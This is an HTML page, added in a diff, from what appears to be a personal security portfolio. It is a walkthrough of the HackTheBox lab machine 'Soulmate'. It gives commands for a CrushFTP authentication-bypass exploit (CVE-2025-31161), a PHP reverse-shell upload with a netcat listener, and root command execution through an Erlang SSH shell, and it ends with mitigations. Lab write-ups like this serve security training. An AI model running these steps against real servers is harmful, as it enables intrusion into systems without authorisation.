@@ -1,0 +1,176 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="machine-name" content="Soulmate">
+    <meta name="machine-platform" content="HackTheBox">
+    <meta name="machine-os" content="Linux">
+    <meta name="machine-difficulty" content="Easy">
+    <meta name="machine-date" content="2026-11-09">
+    <meta name="machine-tags" content="nmap, ffuf, vhost, crushftp, cve-2025-31161, file-upload, erlang, cve-2025-32433">
+    <meta name="machine-description" content="CVE-2025-31161 in CrushFTP gives admin, a PHP shell via the web root share, hardcoded creds for ben, and an Erlang SSH shell as root.">
+    <title>exo-exe // Soulmate</title>
+    <link rel="stylesheet" href="../css/style.css">
+</head>
+<body>
+    <div id="page-transition-overlay"></div>
+
+    <svg width="0" height="0" style="position:absolute" aria-hidden="true" focusable="false">
+        <filter id="torn" x="-4%" y="-4%" width="108%" height="108%">
+            <feTurbulence type="fractalNoise" baseFrequency=".035" numOctaves="3" seed="11" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="14"/>
+        </filter>
+        <filter id="rough" x="-4%" y="-8%" width="108%" height="116%">
+            <feTurbulence type="fractalNoise" baseFrequency=".09" numOctaves="2" seed="3" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="3.5"/>
+        </filter>
+    </svg>
+
+    <canvas id="matrix-background" aria-hidden="true"></canvas>
+    <button class="sound" id="sound" type="button" aria-pressed="false">[ sound: off ]</button>
+
+    <header class="header">
+        <div class="container">
+            <a href="../portfolio.html#home" class="logo" id="header-logo">
+                <span class="logo-text"></span><span class="blink-cursor">_</span>
+            </a>
+            <button class="menu-toggle" aria-label="Toggle navigation menu">
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+            </button>
+            <nav class="nav">
+                <ul class="nav-list">
+                    <li><a href="../portfolio.html#home" class="nav-link">Home</a></li>
+                    <li><a href="../portfolio.html#about" class="nav-link">About</a></li>
+                    <li><a href="../portfolio.html#projects" class="nav-link">Projects</a></li>
+                    <li><a href="../blog_research.html" class="nav-link">Blog</a></li>
+                    <li><a href="../machines.html" class="nav-link current">Machines</a></li>
+                    <li><a href="../portfolio.html#contact" class="nav-link">Contact</a></li>
+                </ul>
+            </nav>
+        </div>
+    </header>
+
+    <main class="section-padding">
+        <div class="container post-container">
+            <a href="../machines.html" class="post-back">$ cd ../Machines.pwn()</a>
+
+            <article class="flyer post-flyer">
+                <span class="tape a"></span>
+                <span class="tape b"></span>
+
+                <span class="pwned-stamp big">Rooted</span>
+                <header class="post-head">
+                    <h1 class="post-title" data-m="name">Soulmate</h1>
+                    <p class="post-subtitle">CrushFTP auth bypass to the web root, hardcoded creds, then an Erlang shell running as root</p>
+                    <div class="post-meta">
+                        <p class="stamp" data-m="date">Rooted 9th November 2026</p>
+                    </div>
+                    <dl class="machine-info">
+                        <div><dt>Platform</dt><dd data-m="platform">HackTheBox</dd></div>
+                        <div><dt>OS</dt><dd data-m="os">Linux</dd></div>
+                        <div><dt>Difficulty</dt><dd data-m="difficulty"><span class="chip diff diff-easy">Easy</span></dd></div>
+                        <div><dt>Tags</dt><dd data-m="tags">nmap, ffuf, vhost, crushftp, cve-2025-31161, file-upload, erlang, cve-2025-32433</dd></div>
+                    </dl>
+                </header>
+
+                <div class="post-body">
+                    <h2>Summary</h2>
+                    <p>Fuzzing virtual hosts found <code>ftp.soulmate.htb</code> running CrushFTP. <b>CVE-2025-31161</b> let us create our own admin user, reset ben's password, and upload a PHP shell to ben's <code>webProd</code> folder, which is the main site's web root. An Erlang startup script run by root had ben's password hardcoded. It also started an Erlang SSH daemon on localhost:2222 as root, and logging into it gave an Erlang shell where <code>os:cmd()</code> ran commands as root.</p>
+                    <h2>Enumeration</h2>
+                    <p>Full TCP scan:</p>
+                    <pre><code>nmap -sT -sV -sC -p0- -T4 10.129.231.23 -oA Soulmate
+</code></pre>
+                    <img src="../images/machines/soulmate/soulmate-01.webp" alt="Soulmate screenshot 1" loading="lazy">
+                    <p>Only SSH and nginx on port 80. The web server redirects to <code>soulmate.htb</code>, so we add it to <code>/etc/hosts</code>:</p>
+                    <pre><code>10.129.231.23  soulmate.htb
+</code></pre>
+                    <p>The site is a dating platform with registration, login and profile pages:</p>
+                    <img src="../images/machines/soulmate/soulmate-02.webp" alt="Soulmate screenshot 2" loading="lazy">
+                    <h3>Virtual host discovery</h3>
+                    <p>The main site doesn't give much, so we fuzz the <code>Host</code> header for other virtual hosts. <code>-ac</code> auto-calibrates to filter out the default response:</p>
+                    <pre><code>ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-110000.txt -u http://soulmate.htb -H &quot;Host: FUZZ.soulmate.htb&quot; -ac
+</code></pre>
+                    <img src="../images/machines/soulmate/soulmate-03.webp" alt="Soulmate screenshot 3" loading="lazy">
+                    <p>That finds <code>ftp.soulmate.htb</code>, which we add to <code>/etc/hosts</code> as well:</p>
+                    <pre><code>10.129.231.23  soulmate.htb ftp.soulmate.htb
+</code></pre>
+                    <p>It's a <strong>CrushFTP</strong> web interface:</p>
+                    <img src="../images/machines/soulmate/soulmate-04.webp" alt="Soulmate screenshot 4" loading="lazy">
+                    <p>The default credentials <code>crushadmin:crushadmin</code> don't work.</p>
+                    <h2>Foothold</h2>
+                    <h3>CVE-2025-31161: CrushFTP authentication bypass</h3>
+                    <p>Searching for recent CrushFTP vulnerabilities turns up <strong>CVE-2025-31161</strong>, which affects versions 10 before 10.8.4 and 11 before 11.3.1. It's an authentication bypass in how CrushFTP handles AWS4-HMAC style authorization headers. An unauthenticated attacker can act as an existing user, including an admin, through the API.</p>
+                    <p>A public proof of concept uses this to create a brand new admin account:</p>
+                    <pre><code>git clone https://github.com/Immersive-Labs-Sec/CVE-2025-31161
+cd CVE-2025-31161
+python3 cve-2025-31161.py --target_host ftp.soulmate.htb --port 80 --target_user root --new_user olly --password 'Password123!'
+</code></pre>
+                    <p>We can now log into CrushFTP with our new admin account.</p>
+                    <h3>Taking over ben's account</h3>
+                    <p>In the Admin panel, <strong>User Manager</strong> lists the existing users. The user <code>ben</code> has access to a folder called <code>webProd</code>. Looking at its contents (<code>index.php</code>, <code>login.php</code>, <code>dashboard.php</code> and so on), it's the web root of <code>soulmate.htb</code>.</p>
+                    <p>As an admin we can set a new password for ben in User Manager and save. Then we log out and back in as ben.</p>
+                    <h3>Uploading a web shell</h3>
+                    <p>As ben we can upload files to <code>webProd</code>, and anything placed there is served and executed by the main site. We upload a PHP reverse shell (pentestmonkey's, edited with our IP and port) as <code>shell.php</code>, start a listener and browse to it:</p>
+                    <pre><code>nc -lnvp 9001
+curl http://soulmate.htb/shell.php
+</code></pre>
+                    <p>That gives a shell as <code>www-data</code>, which we stabilise:</p>
+                    <pre><code>python3 -c 'import pty; pty.spawn(&quot;/bin/bash&quot;)'
+</code></pre>
+                    <h3>Credentials in an Erlang script</h3>
+                    <p><code>/etc/passwd</code> shows one real user, <code>ben</code>. Running pspy shows root running a custom Erlang script:</p>
+                    <pre><code>/usr/local/lib/erlang_login/start.escript
+</code></pre>
+                    <p>The script is readable. It starts an SSH daemon written in Erlang, listening on localhost port 2222, and it has ben's password hardcoded in the config:</p>
+                    <pre><code>cat /usr/local/lib/erlang_login/start.escript
+...
+{user_passwords, [{&quot;ben&quot;, &quot;HouseH0ldings998&quot;}]},
+...
+</code></pre>
+                    <p>The password is reused for ben's Linux account, so we can SSH in as ben and read the user flag:</p>
+                    <pre><code>ssh ben@soulmate.htb
+</code></pre>
+                    <h2>Privilege Escalation</h2>
+                    <h3>Erlang SSH on port 2222</h3>
+                    <p>Checking listening ports as ben shows the Erlang service on localhost only:</p>
+                    <pre><code>ss -tlnp
+nc 127.0.0.1 2222
+SSH-2.0-Erlang/5.2.9
+</code></pre>
+                    <p>The process list showed <code>start.escript</code> running as <strong>root</strong>. Unlike OpenSSH, an Erlang SSH daemon doesn't give you a system shell. It drops you into an Erlang shell running inside the Erlang VM, with the VM's privileges.</p>
+                    <p>We log in with ben's credentials:</p>
+                    <pre><code>ssh ben@127.0.0.1 -p 2222
+</code></pre>
+                    <p>That lands us at an Erlang prompt (<code>(ssh_runner@soulmate)1&gt;</code>). Erlang can run operating system commands with <code>os:cmd/1</code>, and since the VM is running as root, so do the commands:</p>
+                    <pre><code>os:cmd(&quot;id&quot;).
+os:cmd(&quot;cat /root/root.txt&quot;).
+</code></pre>
+                    <p>That gives us the root flag. This version of Erlang/OTP SSH (5.2.9) is also vulnerable to <strong>CVE-2025-32433</strong>, an unauthenticated RCE in the SSH protocol handling. It means the root path doesn't even need ben's password; any local user that can reach port 2222 could use it.</p>
+                    <h2>Flags</h2>
+                    <p>user.txt and root.txt captured (values not published).</p>
+                    <h2>Lessons &amp; Mitigations</h2>
+                    <p>Virtual host fuzzing found the real attack surface here. Recent CVEs in file transfer products are worth checking straight away. Watching root's processes with pspy led to both the credentials and the root path.</p>
+                    <ul>
+                        <li>Patch CrushFTP to 10.8.4 / 11.3.1 or later and don't expose the admin interface.</li>
+                        <li>Don't give file transfer accounts write access to a live web root.</li>
+                        <li>Keep credentials out of scripts; use a secrets store or root-only config.</li>
+                        <li>Run internal services as unprivileged users and patch Erlang/OTP for CVE-2025-32433.</li>
+                    </ul>
+                </div>
+            </article>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="container">
+            <p>&copy; 2025 exo-exe. All rights reserved. // System online.</p>
+            <p class="note-null">0x00 = null byte. End of string.</p>
+        </div>
+    </footer>
+
+    <script src="../js/script.js"></script>
+</body>
+</html>
